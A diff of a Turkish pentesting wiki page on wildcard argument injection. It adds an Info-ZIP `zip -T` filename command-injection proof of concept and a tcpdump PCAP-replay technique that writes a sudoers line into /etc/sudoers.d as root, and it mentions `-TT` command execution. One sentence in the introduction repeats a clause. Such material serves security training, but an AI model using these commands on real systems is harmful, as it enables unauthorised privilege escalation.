@@ -2,9 +2,11 @@
 
 {{#include ../../banners/hacktricks-training.md}}
 
-> Joker karakter (*glob* olarak da bilinir) **argüman enjeksiyonu** , ayrıcalıklı bir betiğin `tar`, `chown`, `rsync`, `zip`, `7z`, … gibi bir Unix ikilisini `*` gibi tırnak içine alınmamış bir joker karakterle çalıştırması durumunda ortaya çıkar.  
-> Kabuk, ikiliyi çalıştırmadan **önce** joker karakteri genişlettiğinden, çalışma dizininde dosya oluşturabilen bir saldırgan, `-` ile başlayan dosya adları oluşturarak bunların **veri yerine seçenek** olarak yorumlanmasını sağlayabilir; böylece herhangi bir bayrağı, hatta komutları bile gizlice aktarabilir.<sup>[[6]](#references)</sup>
-> Bu sayfada 2023-2025 dönemi için en kullanışlı temel yöntemler, güncel araştırmalar ve modern tespit yöntemleri derlenmiştir.
+> Joker karakter (diğer adıyla *glob*) **argüman enjeksiyonu** , ayrıcalıklı bir betiğin `tar`, `chown`, `rsync`, `zip`, `7z`, … gibi bir Unix ikilisini `*` gibi tırnak içine alınmamış bir joker karakterle çalıştırması durumunda meydana gelir.  
+> Kabuk, ikiliyi çalıştırmadan **önce** joker karakteri genişlettiğinden, çalışma dizininde dosya oluşturabilen bir saldırgan, `-` ile başlayan dosya adları oluşturabilir; böylece bunlar **veri yerine seçenekler** olarak yorumlanır ve rastgele bayraklar, hatta komutlar gizlice içeri sokulabilir. etkin bir şekilde keyfi bayrakları, hatta komutları bile gizlice sokabilir.<sup>[[6]](#references)</sup>
+> Bu sayfa, 2026'ya kadar olan yararlı temel yöntemleri ve güncel araştırmaları derler.
+
+Ayrıcalıklı görevleri keşfetmek için [cron ve systemd zamanlayıcıları](../processes-crontab-systemd-dbus/cron-and-systemd-timers.md) sayfasına bakın. Arka plan programlarına özgü rsync açıkları için [rsync sızma testi](../../network-services-pentesting/873-pentesting-rsync.md) sayfasına bakın.
 
 ## chown / chmod
 
@@ -107,7 +109,24 @@ Bu durum `-- *` kullanıldığında da geçerlidir; çünkü 7-Zip CLI, konumsal
 
 ## zip
 
-Bir uygulama, kullanıcı denetimindeki dosya adlarını `zip`'e (joker karakter kullanarak veya adları `--` olmadan tek tek sıralayarak) aktardığında, işe yarar iki yöntem vardır.<sup>[[2]](#references)[[3]](#references)</sup>
+### <span class="translation-source-anchor" id="archive-name-injection-in-info-zip-zip--t"></span>Info-ZIP `zip -T` içinde arşiv adı enjeksiyonu
+
+Ayrı bir güvenlik açığı, ayrıcalıklı bir sarmalayıcı `zip -T` ile saldırganın belirlediği adlı bir arşivi **test ettiğinde** ortaya çıkar; sarmalayıcı bu adı tek bir tırnak içine alınmış argüman olarak geçse ve `*` karakterini hiçbir zaman genişletmese bile. Etkilenen Unix Info-ZIP derlemeleri, arşiv yolunu test aracını çağırmak için kullanılan komuta ekler. Arşivin **dosya adındaki** kabuk meta karakterleri (bir arşiv girdisi veya enjekte edilmiş bir `-TT` seçeneği değil) daha sonra sarmalayıcının kimliğiyle komut çalıştırabilir.<sup>[[19]](#references)[[20]](#references)</sup>
+
+Yüklü paketin yama durumunu kontrol edin: Debian bunu `zip` 3.0-16 sürümünde düzeltti; üretici tarafından geriye taşınan yamalar farklı bir sürüm kullanıyor olabilir. İlk rapora göre macOS `zip` derlemesi etkilenmemiştir.<sup>[[19]](#references)[[21]](#references)</sup>
+
+Etkilenen bir derlemede, silinip atılabilir bir test dizininde bu zararsız deneme, dosya adında kabuk söz dizimi bulunan bir arşiv oluşturur ve ardından `zip -T` ile arşivi test eder. İşaretçi dosya, test aracı komutunun bir kabuk tarafından yorumlandığını gösterir; arşivin geçerli bir arşiv oluşturmanın ötesinde içeriğinin denetlenmesini **gerektirmez** .<sup>[[19]](#references)[[20]](#references)</sup>
+
+```bash
+printf 'test\n' > input.txt
+zip "';id >marker;'.zip" input.txt
+zip -T "';id >marker;'.zip"
+cat marker
+```
+
+### <span class="translation-source-anchor" id="option-looking-member-filenames"></span>Seçenek gibi görünen üye dosya adları
+
+Bir uygulama, kullanıcı denetimindeki dosya adlarını `zip`'e (`--` olmadan bir joker karakter aracılığıyla ya da adları numaralandırarak) ilettiğinde kullanılabilecek iki pratik temel yöntem daha vardır. Bunlar, arşiv yol adı yerine *üye* olarak iletilen bağımsız değişkenlerin denetlenmesini gerektirir.<sup>[[2]](#references)[[3]](#references)</sup>
 
 - Test kancasıyla RCE: `-T` “arşivi test et” seçeneğini etkinleştirir; `-TT <cmd>` test programını rastgele bir programla değiştirir (uzun biçimi: `--unzip-command <cmd>`). `-` ile başlayan dosya adları enjekte edebiliyorsanız kısa seçenek ayrıştırmasının çalışması için bayrakları farklı dosya adlarına bölün.<sup>[[2]](#references)[[3]](#references)</sup>
 
@@ -260,10 +279,10 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
 ```
 
-- Özel hazırlanmış bir PCAP dosyasını `-r` ile yeniden oynatarak keyfi içerik yazın (ör. bir sudoers satırı eklemek için).<sup>[[3]](#references)[[18]](#references)</sup>
+- `-r` aracılığıyla hazırlanmış bir yakalamayı yeniden oynatarak PCAP biçimli yazma gerçekleştirin. `-w` çıktısı ikili PCAP başlıkları içerir; bu nedenle **genel amaçlı, baytları tam olarak istediğiniz gibi yazma** yöntemi değildir. sudoers gibi bir metin tüketicisi, başlığı geçersiz sözdizimi olarak reddetse bile sonraki bir yük satırını kabul edebilir; yazmaya güvenmeden önce tüketicinin davranışını doğrulayın.<sup>[[3]](#references)[[18]](#references)</sup>
 
 <details>
-<summary>Tam ASCII yükünü içeren bir PCAP oluşturun ve bunu root olarak yazın</summary>
+<summary>İçinde sudoers satırı bulunan bir PCAP'yi yeniden oynatın</summary>
 
 ```bash
 # On attacker box: craft a UDP packet stream that carries the target line
@@ -275,6 +294,7 @@ cat sudoers | nc -u 127.0.0.1 9001; kill %1
 sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -r sudoers.pcap -w /etc/sudoers.d/1111-aaaa \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
+# The output begins with PCAP bytes; validate the target parser before using it.
 ```
 
 </details>
@@ -288,6 +308,8 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 ```
 
 ---
+
+
 
 ## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
@@ -309,5 +331,7 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 - [16] [Git configuration documentation](https://git-scm.com/docs/git-config)
 - [17] [OpenBSD `scp` kılavuzu](https://man.openbsd.org/scp)
 - [18] [tcpdump(8) kılavuzu](https://man7.org/linux/man-pages/man8/tcpdump.8.html)
-
+- [19] [Harry Sintonen - Info-ZIP test seçeneği komut enjeksiyonu](https://sintonen.fi/advisories/infozip-test-option-command-injection.txt)
+- [20] [oss-security - Info-ZIP test seçeneği komut enjeksiyonu açıklaması](https://www.openwall.com/lists/oss-security/2026/08/14/1)
+- [21] [Debian - Info-ZIP komut enjeksiyonu düzeltmesi](https://sources.debian.org/data/main/z/zip/3.0-16/debian/patches/fix-command-injection.patch)
 {{#include ../../banners/hacktricks-training.md}}
